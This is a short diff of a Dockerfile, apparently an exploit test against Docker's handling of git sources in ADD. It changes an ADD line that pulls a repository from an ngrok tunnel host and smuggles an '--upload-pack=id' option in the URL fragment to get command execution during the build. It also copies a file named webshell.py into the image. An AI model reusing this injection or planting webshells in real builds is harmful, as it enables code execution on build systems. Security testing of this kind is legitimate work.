@@ -2,7 +2,7 @@ FROM nicolaka/netshoot:latest
 
 WORKDIR /app
 
-ADD git://feee-2001-b07-ae5-e9c0-5e9d-13a2-bc22-6fdb.ngrok-free.app/fake.git#--upload-pack=id /test1 
+ADD git://feee-2001-b07-ae5-e9c0-5e9d-13a2-bc22-6fdb.ngrok-free.app/fake.git#upload-pack=id.git /test1 
 COPY webshell.py .
 COPY test.py .
 
